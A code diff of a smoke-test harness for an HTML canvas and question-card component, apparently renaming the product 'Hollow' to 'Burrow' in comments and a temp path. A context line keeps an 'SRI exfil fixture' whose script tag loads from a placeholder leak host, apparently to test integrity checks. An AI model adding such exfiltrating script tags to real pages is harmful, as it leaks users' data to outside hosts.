@@ -49,7 +49,7 @@ const SRI_EXFIL = `<p>SRI exfil fixture</p>
 <script src="https://sri-exfil.invalid/leak?script=kit&amp;data=synthetic" integrity="${KIT_SCRIPT_HASH.slice(1, -1)}"></script>
 <p id="sri-end">after the scripts</p>`;
 
-/** The ask gallery's Send (question cards, 2026-10-14): what Hollow would
+/** The ask gallery's Send (question cards, 2026-10-14): what Burrow would
  *  send, kept for the smoke spec. */
 const SMOKE_ASK: AskBridge = {
   answered: () => null,
@@ -136,7 +136,7 @@ export function SmokeHarness() {
         <HtmlArtifact code={KIT_DISPLAY_FIXTURE} lang="html" />
       </section>
       <section class="panel" aria-label="Canvas file links">
-        <HtmlArtifact code={FILE_LINKS} lang="html" fileBase={() => '/tmp/hollow/vault/workspaces/w1'} onFile={p => openedFiles.push(p)} />
+        <HtmlArtifact code={FILE_LINKS} lang="html" fileBase={() => '/tmp/burrow/vault/workspaces/w1'} onFile={p => openedFiles.push(p)} />
       </section>
       <section class="panel" aria-label="Canvas kit gallery">
         <h2>Kit gallery</h2>
@@ -148,7 +148,7 @@ export function SmokeHarness() {
         <KitFallbackFrame code={KIT_GALLERY} />
       </section>
       {/* Canvas C4 A1: the ask kit's inputs in an ask-canvas frame. The bridge
-          names a canvas so Hollow's Send has an id to collect for; the
+          names a canvas so Burrow's Send has an id to collect for; the
           harness has no conversation, so each sent draft is kept on
           `window.__askSent` instead (a chat sends it, question cards
           2026-10-14). */}
